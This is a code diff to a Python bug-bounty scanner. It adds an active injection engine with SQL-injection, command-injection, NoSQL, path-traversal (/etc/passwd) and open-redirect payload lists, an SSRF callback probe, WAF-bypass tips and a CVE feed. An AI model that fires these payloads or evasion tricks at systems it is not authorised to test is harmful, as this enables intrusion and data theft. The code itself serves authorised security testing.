@@ -5,6 +5,58 @@ bounty_recon.py — All-in-one Bug Bounty Recon, Scanner & AI Triage
 Version : see VERSION constant below (single source of truth)
 License : MIT
 
+New in v5.1 (deep active injection + fresh-CVE grabbing, 2026):
+  ✦ WHY SCANS RETURNED NOTHING, FIXED — the v4.x detectors only probed the base
+    URL and a few param names visible in ONE page, so a target whose homepage has
+    no query string yielded nothing. v5.1 adds a DEEP engine (`--deep`) that takes
+    the WHOLE discovered surface (wayback + param-mine + JS endpoints + live
+    hosts) and actively tests EVERY parameter for:
+      • SQLi  — error-based (DB-error fingerprint, injection-confirmed), boolean-
+                based (differential length/status), time-based (Welch t>3 over
+                interleaved samples; --active only)
+      • OS command injection — time-based + OOB (--active only)  → Critical
+      • NoSQLi — Mongo operator injection ([$ne]/[$regex]) differential
+      • LFI / path traversal — confirmed only when real file content returns
+      • open redirect — confirmed by an off-site Location header
+      • SSRF — OOB callback (--active) with a unique token
+      • reflected XSS + SSTI — now run across every parameterised URL, not just base
+    Intrusive probes (time-based, command-injection, OOB) fire ONLY under --active.
+  ✦ --cve-feed              — live NVD API 2.0 feed: fresh CVE leads matched to each
+                             detected technology (only generic product names leave
+                             the host, never the target identity).
+  ✦ nuclei runner          — now includes the `cve` template tag (+ takeover,
+                             default-login, intrusive) and `--update-templates`
+                             grabs the newest templates first ("all CVEs + new ones").
+  ✦ 403 bypass             — WebDAV verbs (PROPFIND/MOVE/COPY/MKCOL/LOCK) added to
+                             method tampering (2025 403-bypass write-ups + HackTricks).
+  ✦ --redteam / --full now include --deep and the CVE feed.
+  (Grounded in security-arsenal + public 2024-2026 write-ups; see README Sources.)
+
+New in v5.0 (manual-methods + WAF/403 bypass overhaul, 2026):
+  ✦ 403/401 bypass engine    — now treats a STATUS CHANGE as a signal, not only a
+                               200. A WAF/edge 403 that becomes 302/301/307/405/500
+                               on a mutated request is the classic "403→302" tell
+                               that a different (often unprotected) code path was
+                               reached — exactly the hole Burp users chase by hand.
+                               Adds HTTP method tampering (GET→POST/PUT/PATCH/TRACE/
+                               arbitrary), ~30 path-normalisation variants, trusted-
+                               proxy header COMBOS, and emits copy-paste curl + ffuf
+                               one-liners for every candidate.
+  ✦ --manual / MANUAL playbook — the tool is no longer automation-only. Every scan
+                               can emit a per-surface MANUAL testing playbook
+                               (params, forms, JWT, GraphQL, uploads, auth, SSRF,
+                               XSS, SQLi, SSTI) with ready one-liners (curl, ffuf,
+                               sqlmap, dalfox, nuclei, wscat) and a red-team chaining
+                               matrix — so you can drive the manual tries by hand.
+  ✦ --tools                   — audits which offensive CLIs are installed (subfinder,
+                               httpx, katana, gau, dalfox, nuclei, ffuf, sqlmap, gf,
+                               dnsx, naabu, waybackurls, arjun) and prints install
+                               hints + target-wired one-liners for the missing ones.
+  ✦ --redteam                 — bundle: --full + --manual + method/path/header bypass
+                               + TLS downgrade, red-team framed report.
+  ✦ fingerprint_waf           — more vendors + evaluation-ordered bypass tips
+                               (encoding → parser-quirk → protocol → vendor-specific).
+
 New in v4.10 (false-positive fixes found on a live target, 2026):
   ✦ CVE fingerprint          — ignore 3xx redirects and strip the echoed request
                                path from HEADERS too, so a 308 to '/moveit/' no
@@ -153,6 +205,7 @@ import concurrent.futures
 import time
 import random
 import string
+import math
 
 # ── Optional deps ─────────────────────────────────────────────────────────────
 try:
@@ -190,7 +243,7 @@ except ImportError:
     HAS_PLAYWRIGHT = False
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "4.10.0"
+VERSION  = "5.1.0"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -485,6 +538,16 @@ WAF_SIGNATURES = {
     "Barracuda":    ["barra_counter_session", "barracuda"],
     "Fortinet":     ["fortigate", "fortiweb", "x-waf-event-info"],
     "Sophos":       ["x-sxf-cid", "sophosxl"],
+    "Azure Front Door": ["x-azure-ref", "x-fd-int-roxy-purgeid", "x-ms-ref"],
+    "Fastly":       ["fastly-io-info", "x-served-by: cache-", "x-fastly"],
+    "Google Cloud Armor": ["via: 1.1 google", "x-cloud-trace-context"],
+    "Wallarm":      ["nginx-wallarm", "x-wallarm"],
+    "Reblaze":      ["rbzid", "x-rbz"],
+    "StackPath":    ["x-sp-", "stackpath"],
+    "DDoS-Guard":   ["__ddg", "ddos-guard", "server: ddos-guard"],
+    "NSFocus":      ["nsfocus"],
+    "Radware":      ["x-sl-compstate", "rdwr"],
+    "Citrix NetScaler": ["ns_af=", "citrix_ns_id", "nsc_"],
 }
 
 # ── Cloud metadata IPs ────────────────────────────────────────────────────────
@@ -819,31 +882,47 @@ def fingerprint_waf(url: str) -> dict:
     except Exception:
         pass
 
-    # Add bypass tips per vendor
+    # Add bypass tips per vendor.
+    # Order matters (arsenal WAF-evaluation order): most engagements succeed at
+    # step 1-2 because the WAF and origin disagree on what a "valid" request is.
+    #   1) encoding tricks  2) parser quirks  3) protocol-level  4) vendor-specific
     if result["vendor"]:
+        GENERIC_ORDER = [
+            "1. ENCODING: case-vary (SeLeCt), URL-encode once then twice (%2527), "
+            "unicode-escape (\\u003c), HTML-entity (&#x3c;), UTF-8 overlong (%c0%ae).",
+            "2. PARSER QUIRK: switch Content-Type (application/json ↔ x-www-form-urlencoded), "
+            "JSON \\u escapes mid-keyword, multipart/form-data boundary tricks, XML namespace.",
+            "3. PROTOCOL: try HTTP/1.1 vs HTTP/2 (WAF may inspect only one), add a second "
+            "duplicate param (HPP: ?id=1&id=2), X-Original-URL / X-Rewrite-URL, Host-header injection.",
+            "4. ACCESS-PATH: 403→302/405 path-norm + method tampering (see --access-bypass).",
+        ]
         tips = {
             "Cloudflare": [
-                "Use chunked encoding: Transfer-Encoding: chunked",
-                "Try Unicode lookalikes for blocked keywords",
-                "HTTP/2 smuggling (CL.0 technique)",
-                "X-Forwarded-For: 127.0.0.1 — may bypass IP rules",
+                "cdn-cgi: origin-IP disclosure — find the real origin (Shodan/censys ssl.cert.serial) and hit it directly, skipping the WAF entirely.",
+                "Chunked Transfer-Encoding + body split; HTTP/2 CL.0 desync on older origins.",
+                "Unicode confusables for blocked keywords; nested URL-encoding of payload.",
             ],
             "Akamai": [
-                "Add extra whitespace inside SQL keywords: SE LECT",
-                "HTTP parameter pollution: ?id=1&id=2",
-                "Try alternate HTTP methods: PUT, PATCH",
+                "Whitespace inside SQL keywords (SE%09LECT); HTTP parameter pollution ?id=1&id=2.",
+                "True-Client-IP / X-Akamai-* trusted headers; try PUT/PATCH where GET is filtered.",
             ],
             "Imperva": [
-                "Use comment injection: SE/**/LECT",
-                "URL-encode payload twice: %2527",
-                "Try multipart/form-data for POST payloads",
+                "Comment injection SE/**/LECT; double URL-encode (%2527); multipart/form-data POST body.",
+                "visid_incap cookie pinning — vary it; try application/json where form-encoded is filtered.",
+            ],
+            "AWS WAF": [
+                "Size-based rule gap: pad the body past the WAF inspection limit (8KB/body) so the payload lands after the inspected prefix.",
+                "JSON body with nested/escaped keyword; mixed-case; URL-encoded.",
+            ],
+            "F5 BIG-IP": [
+                "ASM signature gaps: parameter-name pollution, overlong UTF-8, request smuggling on older TMOS.",
+                "'Request Rejected / support id' page is a 200 block — vary encoding until status/body changes.",
+            ],
+            "Fastly": [
+                "VCL cache quirks: path-normalisation Web-Cache-Deception; vary Host/X-Forwarded-Host.",
             ],
         }
-        result["bypass_tips"] = tips.get(result["vendor"], [
-            "Try Base64 data URI encoding",
-            "Use ${IFS} for space in cmd injection",
-            "Try tab character (%09) instead of space",
-        ])
+        result["bypass_tips"] = tips.get(result["vendor"], []) + GENERIC_ORDER
 
     return result
 
@@ -1427,6 +1506,393 @@ def detect_lfi_xxe_surface(base_url: str) -> list:
         pass
 
     return findings
+
+# ══════════════════════════════════════════════════════════════════════════════
+# v5.1 — DEEP ACTIVE INJECTION ENGINE
+# ------------------------------------------------------------------------------
+# The v4.x detectors only probed the base URL and a few param names visible in
+# ONE page's HTML, so real scans with no query string on the homepage returned
+# nothing. This engine takes the FULL discovered surface (wayback + param-mine +
+# JS endpoints + live hosts), and for every parameter actively tests SQLi
+# (error / boolean / time), command injection, NoSQLi, LFI, XSS reflection,
+# open-redirect and SSRF — each with a differential + marker + re-confirm gate so
+# a lead is only reported when it genuinely behaves like the bug. Time-based and
+# OOB/command-injection probes fire ONLY under --active. Authorised targets only.
+# ══════════════════════════════════════════════════════════════════════════════
+
+# DB error fingerprints (substring match, lower-cased) → engine name.
+SQL_ERROR_SIGNATURES = [
+    ("you have an error in your sql syntax", "MySQL"),
+    ("warning: mysql", "MySQL"), ("mysqli_", "MySQL"), ("mysql_fetch", "MySQL"),
+    ("unclosed quotation mark after the character string", "MSSQL"),
+    ("quoted string not properly terminated", "Oracle"),
+    ("ora-00933", "Oracle"), ("ora-01756", "Oracle"),
+    ("pg_query():", "PostgreSQL"), ("postgresql", "PostgreSQL"),
+    ("syntax error at or near", "PostgreSQL"),
+    ("sqlite3::", "SQLite"), ("sqlite_error", "SQLite"),
+    ("org.hibernate", "Hibernate/JPA"), ("sqlexception", "JDBC"),
+    ("odbc sql", "ODBC"), ("db2 sql error", "DB2"),
+]
+
+SQLI_ERROR_PROBES = ["'", "\"", "')", "';", "`", "\\"]
+# boolean pairs: (true-condition, false-condition)
+SQLI_BOOLEAN_PAIRS = [
+    ("' AND '1'='1", "' AND '1'='2"),
+    ("\" AND \"1\"=\"1", "\" AND \"1\"=\"2"),
+    (" AND 1=1", " AND 1=2"),
+    ("' OR '1'='1' -- -", "' AND '1'='2' -- -"),
+]
+# time-based (active only). %d = delay seconds.
+SQLI_TIME_PROBES = [
+    ("' AND SLEEP(%d)-- -", "MySQL"),
+    ("\" AND SLEEP(%d)-- -", "MySQL"),
+    ("' AND pg_sleep(%d)-- -", "PostgreSQL"),
+    ("'; WAITFOR DELAY '0:0:%d'-- -", "MSSQL"),
+    (" AND SLEEP(%d)", "MySQL-numeric"),
+    ("'||pg_sleep(%d)||'", "PostgreSQL"),
+]
+CMDI_TIME_PROBES = [";sleep %d", "|sleep %d", "`sleep %d`", "$(sleep %d)",
+                    "&&sleep %d", "||sleep %d", "%0asleep %d", ";ping -c %d 127.0.0.1"]
+NOSQLI_PROBES = [
+    ("[$ne]", "x"), ("[$gt]", ""), ("[$regex]", ".*"),
+]
+LFI_PAYLOADS = [
+    "../../../../../../etc/passwd", "....//....//....//....//etc/passwd",
+    "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd", "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    "..%252f..%252f..%252fetc%252fpasswd", "/etc/passwd", "file:///etc/passwd",
+    "....\\\\....\\\\....\\\\windows\\\\win.ini", "..%5c..%5c..%5cwindows%5cwin.ini",
+    "php://filter/convert.base64-encode/resource=index.php",
+]
+OPEN_REDIRECT_PAYLOADS = [
+    "https://evil.example.com", "//evil.example.com", "https:evil.example.com",
+    "https%3A%2F%2Fevil.example.com", "/\\evil.example.com", "https://evil.example.com%2f..",
+    "https://target.evil.example.com", "\\/\\/evil.example.com",
+]
+
+
+def _rand_marker(prefix: str = "bb") -> str:
+    return prefix + "".join(random.choices(string.ascii_lowercase + string.digits, k=8))
+
+
+def _set_param(url: str, param: str, value: str) -> str:
+    """Return `url` with query `param` set to `value` (added if absent)."""
+    from urllib.parse import urlsplit, urlunsplit, parse_qsl, urlencode
+    parts = urlsplit(url)
+    q = dict(parse_qsl(parts.query, keep_blank_values=True))
+    q[param] = value
+    return urlunsplit((parts.scheme, parts.netloc, parts.path or "/",
+                       urlencode(q, safe="*()[]{}/:@!$'"), parts.fragment))
+
+
+def _raw_append(url: str, param: str, raw_value: str) -> str:
+    """Append `param=raw_value` WITHOUT url-encoding the value (for payloads that
+    must hit the server verbatim, e.g. NoSQLi operator keys)."""
+    sep = "&" if "?" in url else "?"
+    return f"{url}{sep}{param}={raw_value}"
+
+
+def _sqli_error_signature(text: str) -> Optional[str]:
+    """Return the DB engine whose error text appears in `text`, else None."""
+    low = (text or "").lower()
+    for sig, engine in SQL_ERROR_SIGNATURES:
+        if sig in low:
+            return engine
+    return None
+
+
+def _lfi_confirmed(text: str) -> bool:
+    """True if the response proves a file read (passwd, win.ini, or php filter b64)."""
+    t = text or ""
+    if re.search(r"root:.*:0:0:", t):
+        return True
+    if "[extensions]" in t.lower() and "win.ini" not in t.lower():  # win.ini body marker
+        return True
+    if re.search(r"\[(fonts|extensions|mci extensions)\]", t, re.I):
+        return True
+    # php://filter base64 of a PHP file → long base64 blob that decodes to "<?php"
+    for blob in re.findall(r"[A-Za-z0-9+/]{40,}={0,2}", t):
+        try:
+            import base64 as _b64
+            dec = _b64.b64decode(blob[: (len(blob) // 4) * 4], validate=False)
+            if b"<?php" in dec[:64] or b"<?=" in dec[:16]:
+                return True
+        except Exception:
+            pass
+    return False
+
+
+def welch_t(a: list, b: list) -> float:
+    """Welch's t-statistic between two samples (timing side-channel)."""
+    import statistics
+    if len(a) < 2 or len(b) < 2:
+        return 0.0
+    ma, mb = statistics.mean(a), statistics.mean(b)
+    va, vb = statistics.variance(a), statistics.variance(b)
+    denom = (va / len(a) + vb / len(b)) ** 0.5
+    return (mb - ma) / denom if denom else 0.0
+
+
+def _body_len(url: str) -> tuple:
+    try:
+        st, _, b = http_get(url, timeout=8)
+        return st, len(b or b"")
+    except Exception:
+        return 0, -1
+
+
+def _time_request(url: str, headers=None, method="GET") -> float:
+    """Return elapsed seconds for one request (inf on error)."""
+    t0 = time.monotonic()
+    try:
+        http_get(url, headers=headers, method=method, timeout=20, follow=False)
+    except Exception:
+        return float("inf")
+    return time.monotonic() - t0
+
+
+def _confirm_time_based(baseline_url: str, probe_url: str, delay: int = 5,
+                        samples: int = 4) -> bool:
+    """Interleave baseline vs probe requests; confirm probe is delay-slower with
+    a Welch t-stat > 3 (statistical-sampling gate — kills jitter FPs)."""
+    base_t, probe_t = [], []
+    for _ in range(samples):
+        base_t.append(_time_request(baseline_url))
+        probe_t.append(_time_request(probe_url))
+    if any(math.isinf(x) for x in probe_t):
+        return False
+    import statistics
+    if statistics.mean(probe_t) - statistics.mean(base_t) < (delay * 0.6):
+        return False
+    return welch_t(base_t, probe_t) > 3.0
+
+
+def deep_sqli_param(url: str, param: str, base_status: int, base_len: int,
+                    active: bool) -> Optional[dict]:
+    """Error-based + boolean-based (+ time-based under --active) SQLi on one param."""
+    # 1) error-based
+    for p in SQLI_ERROR_PROBES:
+        try:
+            st, _, b = http_get(_set_param(url, param, _rand_marker("sq") + p), timeout=8)
+        except Exception:
+            continue
+        engine = _sqli_error_signature(b.decode("utf-8", "replace"))
+        if engine:
+            # confirm the error is injection-triggered: a balanced quote removes it
+            try:
+                _, _, b2 = http_get(_set_param(url, param, _rand_marker("sq") + p + p), timeout=8)
+            except Exception:
+                b2 = b""
+            if not _sqli_error_signature(b2.decode("utf-8", "replace")):
+                return {"severity": "High", "category": "sqli",
+                        "title": f"SQL injection (error-based, {engine}) in '{param}'",
+                        "url": _set_param(url, param, f"PAYLOAD{p}"),
+                        "detail": f"Injecting {p!r} raised a {engine} SQL error; a balanced "
+                                  f"{p+p!r} removed it (error is injection-triggered, not static).",
+                        "command": f"sqlmap -u \"{_set_param(url, param, '1')}\" -p {param} --batch --level 5 --risk 3",
+                        "remediation": "Use parameterised queries / prepared statements; never concatenate input into SQL."}
+    # 2) boolean-based (differential)
+    for p_true, p_false in SQLI_BOOLEAN_PAIRS:
+        try:
+            m = _rand_marker("1")
+            st_t, _, bt = http_get(_set_param(url, param, m + p_true), timeout=8)
+            st_f, _, bf = http_get(_set_param(url, param, m + p_false), timeout=8)
+        except Exception:
+            continue
+        lt, lf = len(bt or b""), len(bf or b"")
+        # TRUE page ≈ baseline, FALSE page materially different, and TRUE≠FALSE
+        if (base_len > 0 and abs(lt - base_len) < max(40, base_len * 0.02)
+                and abs(lt - lf) > max(80, base_len * 0.05) and st_t == base_status):
+            return {"severity": "Medium", "category": "sqli",
+                    "title": f"Possible boolean-based SQLi in '{param}' (needs manual confirm)",
+                    "url": _set_param(url, param, f"PAYLOAD{p_true}"),
+                    "detail": f"TRUE `{p_true}` → {lt}B (≈ baseline {base_len}B); FALSE `{p_false}` "
+                              f"→ {lf}B. Response tracks the boolean condition. Confirm with sqlmap.",
+                    "command": f"sqlmap -u \"{_set_param(url, param, '1')}\" -p {param} --batch --technique=B --level 5",
+                    "remediation": "Use parameterised queries; the response content must not depend on injected SQL truth."}
+    # 3) time-based (active only; statistical sampling)
+    if active:
+        baseline_url = _set_param(url, param, "1")
+        for tmpl, engine in SQLI_TIME_PROBES[:4]:
+            probe = _set_param(url, param, "1" + tmpl % 5)
+            if _confirm_time_based(baseline_url, probe, delay=5, samples=4):
+                return {"severity": "High", "category": "sqli",
+                        "title": f"SQL injection (time-based, {engine}) in '{param}'",
+                        "url": probe,
+                        "detail": f"`{tmpl % 5}` delayed the response ~5s (Welch t>3 over 4 interleaved "
+                                  "samples). Blind SQLi confirmed by timing.",
+                        "command": f"sqlmap -u \"{baseline_url}\" -p {param} --batch --technique=T --level 5",
+                        "remediation": "Use parameterised queries / prepared statements."}
+    return None
+
+
+def deep_cmdi_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
+    """Command injection: OOB (if callback) + time-based. Active only."""
+    if not active:
+        return None
+    baseline_url = _set_param(url, param, "1")
+    for tmpl in CMDI_TIME_PROBES[:6]:
+        probe = _set_param(url, param, "1" + tmpl % 5)
+        if _confirm_time_based(baseline_url, probe, delay=5, samples=4):
+            return {"severity": "Critical", "category": "rce",
+                    "title": f"OS command injection (time-based) in '{param}'",
+                    "url": probe,
+                    "detail": f"`{tmpl % 5}` delayed the response ~5s (Welch t>3). Likely shell exec of "
+                              "user input. Confirm with an OOB callback before reporting.",
+                    "command": f'curl -s "{probe.replace("sleep 5","id")}"   # swap sleep→id, then OOB-confirm',
+                    "remediation": "Never pass user input to a shell; use exec-array APIs with a fixed binary + args."}
+    return None
+
+
+def deep_nosqli_param(url: str, param: str, base_status: int) -> Optional[dict]:
+    """MongoDB-style operator injection via param[$ne]/[$regex] — differential."""
+    for op, val in NOSQLI_PROBES:
+        inj = _raw_append(url, param + op, val)
+        try:
+            st, _, b = http_get(inj, timeout=8)
+        except Exception:
+            continue
+        # a status flip from the normal param, or a login/list that now succeeds
+        if st != base_status and st in (200, 201, 302) and base_status in (400, 401, 403, 404, 500):
+            return {"severity": "High", "category": "nosqli",
+                    "title": f"Possible NoSQL operator injection in '{param}' ({op})",
+                    "url": inj,
+                    "detail": f"`{param}{op}={val}` changed HTTP {base_status}→{st}. MongoDB operator "
+                              "reached the query. Confirm it bypasses auth / returns other users' data.",
+                    "command": f'curl -s "{inj}"',
+                    "remediation": "Reject object-typed values where a string is expected; cast/validate query params."}
+    return None
+
+
+def deep_lfi_param(url: str, param: str) -> Optional[dict]:
+    """Path traversal / LFI — confirmed only when the file content appears."""
+    for payload in LFI_PAYLOADS:
+        try:
+            _, _, b = http_get(_set_param(url, param, payload), timeout=8)
+        except Exception:
+            continue
+        if _lfi_confirmed(b.decode("utf-8", "replace")):
+            return {"severity": "High", "category": "lfi",
+                    "title": f"Local file inclusion / path traversal in '{param}'",
+                    "url": _set_param(url, param, payload),
+                    "detail": f"`{param}={payload}` returned real file content (passwd/win.ini/php-src). "
+                              "Confirmed file read.",
+                    "command": f'curl -s "{_set_param(url, param, payload)}"',
+                    "remediation": "Resolve to a canonical path and confirm it stays within an allowed base dir; use basename()."}
+    return None
+
+
+def deep_open_redirect_param(url: str, param: str) -> Optional[dict]:
+    """Open redirect — confirmed by an off-site Location header."""
+    for payload in OPEN_REDIRECT_PAYLOADS:
+        probe = _set_param(url, param, payload)
+        try:
+            st, h, b = http_get(probe, follow=False, timeout=6)
+        except Exception:
+            continue
+        loc = norm_headers(h).get("location", "")
+        if st in (301, 302, 303, 307, 308) and re.search(r"https?://(?:[^/]*\.)?evil\.example\.com", loc):
+            return {"severity": "Medium", "category": "open-redirect",
+                    "title": f"Open redirect in '{param}'",
+                    "url": probe,
+                    "detail": f"HTTP {st} → Location: {loc[:90]} (attacker-controlled host). "
+                              "Chain to OAuth redirect_uri / token theft for ATO before reporting standalone.",
+                    "command": f'curl -si -o /dev/null -w "%{{http_code}} %{{redirect_url}}\\n" "{probe}"',
+                    "remediation": "Allowlist redirect targets; permit only relative paths or known hosts."}
+    return None
+
+
+def deep_ssrf_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
+    """SSRF — OOB callback (active) else flag metadata-reachable param as a lead."""
+    if active and oob:
+        marker = _rand_marker("ssrf")
+        cb = oob.rstrip("/") + "/" + marker
+        if not cb.startswith("http"):
+            cb = "http://" + cb
+        try:
+            http_get(_set_param(url, param, cb), timeout=10)
+        except Exception:
+            pass
+        return {"severity": "High", "category": "ssrf",
+                "title": f"SSRF probe dispatched on '{param}' — check OOB listener",
+                "url": _set_param(url, param, cb),
+                "detail": f"Injected OOB callback into '{param}'. A hit on {oob} for token {marker} "
+                          "CONFIRMS SSRF; no hit = not confirmed (not a finding on its own).",
+                "command": f'curl -s "{_set_param(url, param, cb)}"   # watch interactsh/Collaborator for {marker}',
+                "remediation": "Allowlist outbound hosts; block RFC1918 + 169.254.169.254; disable unused URL schemes."}
+    return None
+
+
+def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
+                         max_urls: int = 40) -> list:
+    """Collect parameterised URLs from the whole discovered surface.
+
+    Pulls from result.endpoints (wayback/JS), live hosts and scan URLs. When a
+    host has mined param NAMES but no parameterised URL, synthesises test URLs so
+    injection still has something to fire at."""
+    from urllib.parse import urlsplit
+    targets, seen = [], set()
+
+    def _add(u):
+        if not u or u in seen:
+            return
+        seen.add(u)
+        targets.append(u)
+
+    # the explicit base/scan URLs first (a user-supplied --url may carry its own query)
+    if "?" in base_url and "=" in base_url.split("?", 1)[1]:
+        _add(base_url)
+    for u in (result.endpoints or []):
+        if "?" in u and "=" in u.split("?", 1)[1]:
+            _add(u if u.startswith("http") else "https://" + u.lstrip("/"))
+    for u in scan_urls:
+        if "?" in u and "=" in u.split("?", 1)[1]:
+            _add(u)
+    # synthesise from mined parameter names against the base URL + known endpoints
+    mined = (result.parameters or [])[:12]
+    if mined:
+        roots = list(dict.fromkeys([base_url] + scan_urls[:3]
+                                   + [u for u in (result.endpoints or []) if "?" not in u][:5]))
+        for root in roots[:4]:
+            root = root if root.startswith("http") else "https://" + root.lstrip("/")
+            qs = "&".join(f"{p}=1" for p in mined[:8])
+            _add(f"{root}{'&' if '?' in root else '?'}{qs}")
+    return targets[:max_urls]
+
+
+def run_deep_injection(targets: list, oob: str = "", active: bool = False,
+                       max_params: int = 8) -> list:
+    """Drive every per-param deep check across the discovered parameterised URLs."""
+    from urllib.parse import urlsplit, parse_qsl
+    findings, tested = [], set()
+    for url in targets:
+        try:
+            params = [k for k, _ in parse_qsl(urlsplit(url).query, keep_blank_values=True)]
+        except Exception:
+            params = []
+        if not params:
+            continue
+        base_status, base_len = _body_len(url)
+        for param in params[:max_params]:
+            key = (urlsplit(url).netloc + urlsplit(url).path, param)
+            if key in tested:
+                continue
+            tested.add(key)
+            for fn in (
+                lambda: deep_sqli_param(url, param, base_status, base_len, active),
+                lambda: deep_lfi_param(url, param),
+                lambda: deep_nosqli_param(url, param, base_status),
+                lambda: deep_open_redirect_param(url, param),
+                lambda: deep_cmdi_param(url, param, oob, active),
+                lambda: deep_ssrf_param(url, param, oob, active),
+            ):
+                try:
+                    f = fn()
+                except Exception:
+                    f = None
+                if f:
+                    findings.append(f)
+    return findings
+
 
 # ── NEW: Wayback canary parameter extraction ──────────────────────────────────
 def fetch_wayback_params(domain: str, limit: int = 200) -> list:
@@ -2020,20 +2486,32 @@ def check_s3_buckets(domain: str) -> list:
             except Exception: pass
     return findings
 
-def run_nuclei(target: str, out_dir: Path) -> list:
+def run_nuclei(target: str, out_dir: Path, include_cve: bool = True,
+               update_templates: bool = False) -> list:
     findings = []
     nuclei_path = subprocess.run(["which","nuclei"], capture_output=True, text=True).stdout.strip()
     if not nuclei_path:
         return [{"error":"nuclei not found — install: go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest"}]
+    # Grab the newest CVE/exposure templates first ("check all CVE + new ones").
+    if update_templates:
+        try:
+            subprocess.run([nuclei_path, "-update-templates"], timeout=180, capture_output=True)
+        except Exception:
+            pass
     out_file = out_dir / "nuclei_output.jsonl"
     # OAST (interactsh) left ENABLED — it powers nuclei's blind SSRF/RCE/OOB
     # templates, which are among its highest-value checks. The old code passed
     # -no-interactsh, silently disabling all of them.
-    cmd = [nuclei_path, "-u", target,"-tags","misconfig,exposure,config,headers,ssl,file,token,generic",
+    # 'cve' tag added so nuclei's full CVE template set runs (the canonical
+    # "check with all CVEs" engine) alongside the config/exposure checks.
+    tags = "misconfig,exposure,config,headers,ssl,file,token,generic"
+    if include_cve:
+        tags += ",cve,osint,default-login,takeover,intrusive"
+    cmd = [nuclei_path, "-u", target,"-tags",tags,
            "-severity","critical,high,medium,low,info","-jsonl","-o",str(out_file),"-silent",
            "-rl",str(int(HTTP_CFG["rate"]) or 50),"-c",str(HTTP_CFG["threads"])]
     try:
-        subprocess.run(cmd, timeout=240, capture_output=True)
+        subprocess.run(cmd, timeout=600, capture_output=True)
         if out_file.exists():
             for line in out_file.read_text().splitlines():
                 try:
@@ -2045,7 +2523,7 @@ def run_nuclei(target: str, out_dir: Path) -> list:
                         "remediation":n.get("info",{}).get("remediation","")})
                 except Exception: pass
     except subprocess.TimeoutExpired:
-        findings.append({"error":"nuclei timed out (240s)"})
+        findings.append({"error":"nuclei timed out (600s) — narrow scope or lower -rl"})
     except Exception as e:
         findings.append({"error":str(e)})
     return findings
@@ -2182,6 +2660,97 @@ def check_cve_fingerprints(base_url: str) -> list:
                 "command": f'curl -si "{url}"', "remediation": check["remediation"]})
     return findings
 
+# ══════════════════════════════════════════════════════════════════════════════
+# v5.1 — LIVE CVE FEED (fresh CVEs from NVD, keyed to detected technology)
+# Queries the public NVD API 2.0 by product keyword. Only generic product names
+# leave the host (e.g. "nginx") — never the target identity. Graceful on failure.
+# ══════════════════════════════════════════════════════════════════════════════
+NVD_API = "https://services.nvd.nist.gov/rest/json/cves/2.0"
+# tech tokens we will NOT send to NVD (too generic → noise)
+_CVE_FEED_STOPWORDS = {"html", "http", "https", "json", "api", "web", "server",
+                       "javascript", "css", "cdn", "cache", "unknown", "static"}
+
+
+def _cvss_severity(metrics: dict) -> tuple:
+    """Extract (score, label) from an NVD metrics object, preferring CVSS v3.1."""
+    for key in ("cvssMetricV31", "cvssMetricV30", "cvssMetricV2"):
+        arr = metrics.get(key) or []
+        if arr:
+            data = arr[0].get("cvssData", {})
+            score = data.get("baseScore", 0.0)
+            sev = (arr[0].get("baseSeverity") or data.get("baseSeverity") or "").capitalize()
+            if not sev:
+                sev = ("Critical" if score >= 9 else "High" if score >= 7
+                       else "Medium" if score >= 4 else "Low")
+            return float(score or 0), sev
+    return 0.0, "Info"
+
+
+def fetch_cves_for_tech(keyword: str, since_year: int = 2023, limit: int = 8) -> list:
+    """Return recent CVE leads for a product keyword from the live NVD feed."""
+    out = []
+    kw = keyword.strip()
+    if not kw or kw.lower() in _CVE_FEED_STOPWORDS or len(kw) < 3:
+        return out
+    try:
+        url = f"{NVD_API}?keywordSearch={quote(kw)}&resultsPerPage=20"
+        st, _, body = http_get(url, timeout=15)
+        if st != 200:
+            return out
+        data = json.loads(body.decode("utf-8", "replace"))
+    except Exception:
+        return out
+    vulns = data.get("vulnerabilities", []) or []
+    rows = []
+    for v in vulns:
+        cve = v.get("cve", {})
+        cid = cve.get("id", "")
+        published = cve.get("published", "") or ""
+        try:
+            year = int(published[:4])
+        except Exception:
+            year = 0
+        if year < since_year:
+            continue
+        desc = ""
+        for d in cve.get("descriptions", []):
+            if d.get("lang") == "en":
+                desc = d.get("value", ""); break
+        score, sev = _cvss_severity(cve.get("metrics", {}) or {})
+        rows.append((year, score, cid, sev, desc))
+    rows.sort(key=lambda r: (r[0], r[1]), reverse=True)
+    for year, score, cid, sev, desc in rows[:limit]:
+        if sev in ("Info", "Low"):
+            continue
+        out.append({"severity": sev, "category": "cve-feed",
+            "title": f"{cid} — possible match for detected tech '{kw}' (CVSS {score})",
+            "url": f"https://nvd.nist.gov/vuln/detail/{cid}",
+            "detail": f"NVD {year}: {desc[:240]}",
+            "evidence": f"Fetched live from NVD for keyword '{kw}'. LEAD ONLY — confirm the exact "
+                        "product+version is in use and the endpoint is actually vulnerable.",
+            "command": f"nuclei -u <TARGET> -id {cid}   # or search nuclei-templates/ for {cid}",
+            "remediation": f"Verify the running version; patch per the {cid} advisory."})
+    return out
+
+
+def run_cve_feed(result: "ScanResult", max_keywords: int = 10) -> list:
+    """Pull fresh CVE leads for every unique detected technology token."""
+    keywords = set()
+    for techs in (result.technologies or {}).values():
+        for t in techs:
+            # split "nginx 1.18" → "nginx"; keep product words only
+            tok = re.split(r"[\s/]+", str(t))[0].strip().lower()
+            if tok and tok not in _CVE_FEED_STOPWORDS and len(tok) >= 3:
+                keywords.add(tok)
+    findings, seen = [], set()
+    for kw in list(keywords)[:max_keywords]:
+        for f in fetch_cves_for_tech(kw):
+            if f["title"].split(" ")[0] not in seen:
+                seen.add(f["title"].split(" ")[0])
+                findings.append(f)
+    return findings
+
+
 # ── NEW (v4.0): Cache-poisoning / Host-override reflection ────────────────────
 CACHE_POISON_HEADERS = [
     ("X-Forwarded-Host",   "cachepoison.example.com"),
@@ -2205,6 +2774,7 @@ def path_bypass_variants(path: str) -> list:
     p = path if path.startswith("/") else "/" + path
